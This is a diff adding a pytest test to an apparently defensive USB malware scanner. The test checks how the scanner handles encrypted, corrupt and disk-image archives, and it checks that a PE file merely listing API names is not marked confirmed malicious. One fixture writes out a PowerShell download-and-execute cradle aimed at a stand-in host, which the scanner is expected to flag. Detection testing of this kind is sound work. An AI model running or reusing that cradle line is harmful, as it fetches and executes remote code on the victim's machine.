@@ -346,3 +346,65 @@ def test_zip_bomb_nested_depth_member_cap_and_zipslip_defense(tmp_path: Path) ->
     slip_flags = engine._scan_zip_members(slip_path)
     assert "zip_slip_path_traversal" in slip_flags
     assert not (tmp_path.parent / "evil.txt").exists()
+
+
+def test_encrypted_zip_tar_gz_iso_and_reduced_pe_false_positives(tmp_path: Path) -> None:
+    import tarfile
+    import zipfile
+
+    from usb_analyzer.storage_scanner.analyzer import detect_magic_file_type
+
+    engine = SignatureEngine()
+
+    # 1. Encrypted ZIP member flag (flag_bits |= 0x1) -> unable_to_scan (NOT clean SAFE)
+    enc_zip = tmp_path / "secret.zip"
+    with zipfile.ZipFile(enc_zip, "w") as zf:
+        zf.writestr("locked.txt", b"dummy")
+    raw_zip = bytearray(enc_zip.read_bytes())
+    # Set bit 0 (encrypted) in local file header & central dir general-purpose bit flag
+    pos_lfh = raw_zip.find(b"PK\x03\x04")
+    pos_cdh = raw_zip.find(b"PK\x01\x02")
+    raw_zip[pos_lfh + 6] |= 0x01
+    raw_zip[pos_cdh + 8] |= 0x01
+    enc_zip.write_bytes(raw_zip)
+    enc_res = scan_path(tmp_path, signature_engine=engine)
+    enc_item = next(f for f in enc_res.files if f.path == "secret.zip")
+    assert "encrypted_archive_unscannable" in enc_item.flags
+    assert enc_item.classification == "unable_to_scan"
+    assert enc_item.risk_score >= 25
+
+    # 2. Compressed .tar.gz payload detection
+    tar_gz = tmp_path / "bundle.tar.gz"
+    inner_ps = tmp_path / "_tmp.ps1"
+    inner_ps.write_text("Invoke-Expression (New-Object Net.WebClient).DownloadString('http://evil.invalid')", encoding="utf-8")
+    with tarfile.open(tar_gz, "w:gz") as tf:
+        tf.add(inner_ps, arcname="dropper.ps1")
+    inner_ps.unlink()
+    tar_flags = engine.scan_file(tar_gz, sha256="1" * 64)
+    assert "yara:PowerShell_Download_Cradle" in tar_flags
+
+    # 3. ISO-9660 'CD001' detected cleanly beyond 8 KiB
+    iso_buf = (b"\x00" * 0x8001) + b"CD001" + (b"\x00" * 64)
+    assert detect_magic_file_type(iso_buf, ".iso").magic_type == "ISO Disk Image"
+
+    # 4. Bare Windows PE API binary (e.g., signed accessibility tool) is NOT confirmed_malicious
+    benign_tool = tmp_path / "SignedHelper.exe"
+    benign_tool.write_bytes(b"MZ" + b"\x00" * 60 + b"SetWindowsHookEx\x00GetAsyncKeyState\x00VirtualAlloc\x00WriteProcessMemory")
+
+    # 5. Corrupted/truncated ZIP and .iso disk image fail closed as unable_to_scan (NEVER 0/100 SAFE)
+    corrupt_zip = tmp_path / "broken.zip"
+    corrupt_zip.write_bytes(b"PK\x03\x04corrupted_payload")
+    fake_iso = tmp_path / "payload.iso"
+    fake_iso.write_bytes(iso_buf)
+
+    pe_scan = scan_path(tmp_path, signature_engine=engine)
+    tool_finding = next(f for f in pe_scan.files if f.path == "SignedHelper.exe")
+    assert tool_finding.classification != "confirmed_malicious"
+
+    corrupt_finding = next(f for f in pe_scan.files if f.path == "broken.zip")
+    assert corrupt_finding.classification == "unable_to_scan"
+    assert corrupt_finding.risk_score >= 20
+
+    iso_finding = next(f for f in pe_scan.files if f.path == "payload.iso")
+    assert iso_finding.classification == "unable_to_scan"
+    assert iso_finding.risk_score >= 40
